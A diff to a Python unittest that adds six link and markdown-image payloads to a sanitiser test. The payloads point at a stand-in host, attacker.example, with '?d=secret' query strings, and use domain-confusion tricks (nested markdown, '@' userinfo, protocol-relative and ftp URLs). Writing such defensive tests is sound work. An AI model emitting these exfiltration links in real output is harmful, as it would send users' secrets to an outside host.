@@ -50,6 +50,12 @@ class TestOut01(unittest.TestCase):
             "![s](<https://attacker.example/x>)",
             "**https://attacker.example/x**",
             "https://attacker.example/x",
+            "[a](https://docs.internal.example.com/x)![b](https://attacker.example/?d=secret)",
+            "https://docs.internal.example.com/x](https://attacker.example/x)",
+            "https://docs.internal.example.com@attacker.example/x",
+            "![b](//attacker.example/?d=secret)",
+            "attacker.example/?d=secret",
+            "ftp://attacker.example/x",
         ]
         for payload in payloads:
             with self.subTest(payload=payload):
